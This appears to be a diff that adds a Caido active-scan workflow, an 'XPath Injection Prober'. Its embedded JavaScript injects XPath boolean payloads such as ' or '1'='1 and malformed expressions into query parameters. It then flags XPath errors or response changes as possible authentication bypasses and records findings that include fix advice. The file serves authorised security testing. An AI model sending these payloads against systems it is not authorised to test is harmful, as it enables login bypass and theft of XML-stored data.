@@ -1,0 +1,91 @@
+{
+  "description": "Injects XPath boolean/true payloads ( ' or '1'='1 ,  ' or 1=1 or '' =' ) and malformed expressions into params; flags XPath error signatures or a true-condition response change (classic auth bypass on XML-backed logins). Covers OWASP XPath Injection Prevention.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 XPath Injection Prober\n * ============================================================================\n *  WHAT IT DOES\n *    Injects XPath boolean/true payloads ( ' or '1'='1 ,  ' or 1=1 or '' =' )\n *    and malformed expressions into params; flags XPath error signatures or a\n *    true-condition response change (classic auth bypass on XML-backed logins).\n *    Covers OWASP XPath Injection Prevention.\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click a login/search request)\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const bodyStr = (b) => { try { if (b && b.toText) return b.toText(); if (b && b.toRaw) return sdk.asString(b.toRaw()); return b ? sdk.asString(b) : \"\"; } catch (e) { return \"\"; } };\n  const errRe = /(XPath|XPathException|SelectNodes|System\\.Xml\\.XPath|MS\\.Internal\\.Xml|org\\.apache\\.xpath|xmlXPathEval|Expected node|Invalid expression)/i;\n  const trues = [\"' or '1'='1\", \"' or 1=1 or ''='\", \"x' or name()='username' or 'x'='y\"];\n  const broken = [\"'\", \"\\\"\", \"' and count(/*)=1 and '1'='1\"];\n  const params = (request.getQuery() || \"\").split(\"&\").filter(Boolean).map((p) => p.split(\"=\")[0]);\n  if (!params.length) { sdk.console.log(\"XPath: no query params (try the login body manually).\"); return; }\n  let base; try { base = await sdk.requests.send(request.toSpec()); } catch (e) { sdk.console.log(\"XPath: baseline failed\"); return; }\n  const baseLen = bodyStr(base.response.getBody()).length, baseCode = base.response.getCode();\n  const send = async (name, pl) => { const spec = request.toSpec(); const parts = (request.getQuery() || \"\").split(\"&\").filter(Boolean).filter((p) => p.split(\"=\")[0] !== name); parts.push(name + \"=\" + encodeURIComponent(pl)); try { spec.setQuery(parts.join(\"&\")); } catch (e) {} return sdk.requests.send(spec); };\n  let hit = false;\n  for (const name of params) {\n    for (const pl of broken) { let res; try { res = await send(name, pl); } catch (e) { continue; } if (errRe.test(bodyStr(res.response.getBody()))) { hit = true; sdk.console.log(`[XPath] error on \"${name}\": ${pl}`); await sdk.findings.create({ title: `XPath injection (error) \u2014 \"${name}\"`, description: `\"${name}\" on ${request.getPath()} (${request.getHost()}) produced an XPath error for ${pl}. Test boolean auth-bypass + blind XPath to dump the XML. Fix: parameterise XPath / escape. See payloads/ldap-xpath/.`, reporter: \"Active: XPath Injection\", request: res.request }); break; } }\n    if (hit) break;\n    for (const pl of trues) { let res; try { res = await send(name, pl); } catch (e) { continue; } const len = bodyStr(res.response.getBody()).length, code = res.response.getCode(); if (Math.abs(len - baseLen) > Math.max(60, baseLen * 0.3) || (code !== baseCode && code < 400)) { hit = true; sdk.console.log(`[XPath] true-condition change on \"${name}\": ${pl}`); await sdk.findings.create({ title: `Possible XPath injection \u2014 \"${name}\"`, description: `Boolean payload on \"${name}\" (${pl}) changed the response (${baseCode}/${baseLen} -> ${code}/${len}) on ${request.getPath()} (${request.getHost()}) \u2014 possible XPath auth bypass. Verify. See payloads/ldap-xpath/.`, reporter: \"Active: XPath Injection\", request: res.request }); break; } }\n    if (hit) break;\n  }\n  if (!hit) sdk.console.log(\"XPath: no error or true-condition change observed.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "bfcc6df9-0114-4055-9dcb-2463bc76a8b3",
+  "kind": "active",
+  "name": "XPath Injection Prober"
+}
